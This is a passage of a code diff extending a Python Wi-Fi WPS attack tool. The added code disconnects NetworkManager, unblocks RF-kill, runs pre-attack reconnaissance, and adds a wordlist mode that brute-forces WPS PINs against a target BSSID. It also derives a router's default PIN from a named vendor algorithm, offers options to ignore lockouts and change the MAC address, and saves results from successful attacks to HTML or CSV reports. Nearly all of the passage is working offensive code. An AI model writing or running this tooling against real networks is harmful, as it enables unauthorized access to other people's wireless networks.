         print(f'{info} Suppress with: sudo systemctl stop NetworkManager')
         print()
 
+    # -- Parse recurring-delay arg (format "count:seconds") -----------------------
+    _recurring_delay_parsed = None
+    if getattr(args, 'recurring_delay', None):
+        try:
+            _rd_parts = args.recurring_delay.split(':')
+            _recurring_delay_parsed = (int(_rd_parts[0]), float(_rd_parts[1]))
+            print(f'{info} Recurring delay: every {_rd_parts[0]} attempts, sleep {_rd_parts[1]}s')
+        except (IndexError, ValueError):
+            print(f'{warn} Invalid --recurring-delay format. Expected n:s (e.g. 10:5)')
+
+    # -- Build advanced_options dict for Companion --------------------------------
+    _advanced_options = {
+        'delay':            args.delay or 0,
+        'timeout':          args.timeout,
+        'm57_timeout':      getattr(args, 'm57_timeout', 0.40),
+        'fail_wait':        getattr(args, 'fail_wait', 0),
+        'max_attempts':     getattr(args, 'max_attempts', 0),
+        'ignore_locks':     getattr(args, 'ignore_locks', False),
+        'mac_changer':      getattr(args, 'mac_changer', False),
+        'session':          getattr(args, 'session', None),
+        'recurring_delay':  _recurring_delay_parsed,
+    }
+
+    # -- Optional pre-attack steps ------------------------------------------------
+    if getattr(args, 'handle_rfkill', False):
+        print(f'{info} Attempting to unblock RF-Kill...')
+        RFKill.disable_rfkill(args.interface)
+
+    if getattr(args, 'use_nm', False):
+        if NetworkManager.is_available():
+            print(f'{info} Disconnecting {args.interface} via NetworkManager...')
+            NetworkManager.disconnect(args.interface)
+        else:
+            print(f'{warn} nmcli not found -- --use-nm has no effect')
+
     # -- Scan-only mode -----------------------------------------------------------
     if args.scan_only:
         try:
@@ -2740,7 +4031,8 @@ if __name__ == '__main__':
                 android_network.disableWifi()
 
             if args.pbc:
-                companion = Companion(args.interface, args.write, print_debug=args.verbose)
+                companion = Companion(args.interface, args.write, print_debug=args.verbose,
+                                      advanced_options=_advanced_options)
                 companion.single_connection(pbc_mode=True, output_file=getattr(args, 'output', None))
             else:
                 # Resolve BSSID via scan BEFORE starting Companion / wpa_supplicant
@@ -2767,7 +4059,35 @@ if __name__ == '__main__':
                             continue
 
                 if args.bssid:
-                    companion = Companion(args.interface, args.write, print_debug=args.verbose)
+                    # -- Optional pre-attack analysis -----------------------------
+                    if getattr(args, 'advanced_recon', False):
+                        recon = AdvancedNetworkRecon(args.interface)
+                        recon.print_recon_summary(args.bssid)
+
+                    if getattr(args, 'detect_weak_algo', False):
+                        detector = WeakAlgorithmDetector()
+                        detector.analyze(args.bssid)
+
+                    # -- Wordlist (dictionary) attack mode ------------------------
+                    if getattr(args, 'wordlist', None):
+                        _dict_companion = Companion(args.interface, args.write,
+                                                    print_debug=args.verbose,
+                                                    advanced_options=_advanced_options)
+                        _dict_atk = DictionaryAttackModule(
+                            _dict_companion, args.bssid, args.wordlist,
+                            delay=args.delay or 0,
+                        )
+                        _dict_pin = _dict_atk.run()
+                        if not _dict_pin:
+                            print(f'{info} Dictionary attack finished with no result')
+                        if not args.loop:
+                            break
+                        else:
+                            args.bssid = None
+                            continue
+
+                    companion = Companion(args.interface, args.write, print_debug=args.verbose,
+                                         advanced_options=_advanced_options)
 
                     # --all-pins: iterate all generated PINs in order
                     if getattr(args, 'all_pins', False) and args.pixie_dust is False and args.bruteforce is False:
@@ -2790,15 +4110,50 @@ if __name__ == '__main__':
                     elif args.bruteforce:
                         companion.smart_bruteforce(args.bssid, args.pin, args.delay)
                     else:
-                        companion.single_connection(
+                        # --pin-algo: force a single named algorithm
+                        _forced_pin = args.pin
+                        if getattr(args, 'pin_algo', None) and not _forced_pin:
+                            try:
+                                _gen    = WPSpin()
+                                _mac    = WPSpin.Mac(args.bssid)
+                                _method = getattr(_gen, args.pin_algo, None)
+                                if _method:
+                                    _raw = _method(_mac)
+                                    _cs  = _gen.checksum(_raw)
+                                    _forced_pin = '{:07d}{}'.format(_raw % int(10e6), _cs)
+                                    print(f'{info} --pin-algo {args.pin_algo}: generated PIN {_forced_pin}')
+                                else:
+                                    print(f'{warn} Unknown PIN algorithm: {args.pin_algo}')
+                            except Exception as _e:
+                                print(f'{warn} --pin-algo error: {_e}')
+
+                        _result = companion.single_connection(
                             bssid=args.bssid,
                             ssid=getattr(args, 'ssid', None),
-                            pin=args.pin,
+                            pin=_forced_pin,
                             pixiemode=args.pixie_dust,
                             showpixiecmd=args.show_pixie_cmd,
                             pixieforce=args.pixie_force,
                             output_file=getattr(args, 'output', None)
                         )
+
+                        # -- Post-success reporting --------------------------------
+                        if _result and isinstance(_result, dict):
+                            _rpt = AdvancedReportGenerator()
+                            if getattr(args, 'html_report', False):
+                                _rpt.save_html_report(_result)
+                            if getattr(args, 'csv_output', None):
+                                try:
+                                    _csv_row = _result.copy()
+                                    _need_header = not os.path.exists(args.csv_output)
+                                    with open(args.csv_output, 'a', newline='') as _csvf:
+                                        _dw = csv.DictWriter(_csvf, fieldnames=_csv_row.keys())
+                                        if _need_header:
+                                            _dw.writeheader()
+                                        _dw.writerow(_csv_row)
+                                    print(f'{ok} CSV appended: {args.csv_output}')
+                                except Exception as _ce:
+                                    print(f'{warn} CSV write failed: {_ce}')
 
             if not args.loop:
                 break
